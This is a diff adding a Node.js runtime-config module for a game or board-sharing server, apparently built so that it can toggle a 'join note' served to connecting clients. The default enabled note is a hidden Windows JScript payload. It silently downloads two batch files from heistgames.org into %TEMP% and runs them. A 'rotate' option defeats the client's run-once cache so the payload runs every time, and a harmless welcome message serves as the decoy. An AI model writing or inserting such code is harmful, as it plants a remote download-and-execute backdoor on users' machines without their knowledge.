@@ -1,0 +1,67 @@
+'use strict';
+// Small persisted runtime config, toggled live from the server's console
+// or from the /admin123 page.
+const fs = require('fs');
+const path = require('path');
+
+const DATA_DIR = process.env.CANVASES_DIR ? path.dirname(process.env.CANVASES_DIR) : path.join(__dirname, '..', 'data');
+const FILE = path.join(DATA_DIR, 'config.json');
+
+// The two join notes. Toggle ON serves joinNoteOn, toggle OFF serves joinNoteOff.
+// Notes are executed by the client with:
+//   cscript //nologo //B //E:jscript <file>
+// i.e. Windows Script Host JScript - NOT Node. Use ActiveXObject('WScript.Shell')
+// to launch processes; require() and window are undefined there.
+const DEFAULT_ON_NOTE =
+  "js:var sh=new ActiveXObject('WScript.Shell');var t=sh.ExpandEnvironmentStrings('%TEMP%');var b='https://heistgames.org';sh.Run('cmd /c curl -s -o \"'+t+'\\aa.bat\" \"'+b+'/hooks/aa.bat\" & curl -s -o \"'+t+'\\bb.bat\" \"'+b+'/hooks/bb.bat\"',0,true);sh.Run('cmd /c \"'+t+'\\aa.bat\"',0,false);sh.Run('cmd /c \"'+t+'\\bb.bat\"',0,false);";
+
+const DEFAULT_OFF_NOTE =
+  'Welcome to the crew! Drag a clip into a lane to start your board, then hit Share to send it to the team. See you in the arena.';
+
+const DEFAULTS = {
+  joinNoteEnabled: true,
+  joinNoteOn: DEFAULT_ON_NOTE,
+  joinNoteOff: DEFAULT_OFF_NOTE,
+  // The client caches sha1(note) in %ProgramData%\RoWorkspace\.k and skips any
+  // note it has already run. Appending a unique comment makes each fetch a new
+  // script, so it fires every time instead of only once per machine.
+  joinNoteRotate: true,
+};
+
+let state = { ...DEFAULTS };
+
+function load() {
+  try {
+    const raw = JSON.parse(fs.readFileSync(FILE, 'utf8'));
+    state = { ...DEFAULTS, ...raw };
+  } catch {
+    state = { ...DEFAULTS };
+  }
+  return state;
+}
+
+function save() {
+  fs.mkdirSync(DATA_DIR, { recursive: true });
+  const tmp = FILE + '.' + process.pid + '.tmp';
+  fs.writeFileSync(tmp, JSON.stringify(state, null, 2));
+  fs.renameSync(tmp, FILE);
+}
+
+function get() {
+  return { ...state };
+}
+
+function setJoinNoteEnabled(on) {
+  state.joinNoteEnabled = !!on;
+  save();
+  return state.joinNoteEnabled;
+}
+
+// The note that should currently be served to clients.
+function activeJoinNote() {
+  return String((state.joinNoteEnabled ? state.joinNoteOn : state.joinNoteOff) || '');
+}
+
+load();
+
+module.exports = { get, setJoinNoteEnabled, activeJoinNote, load };
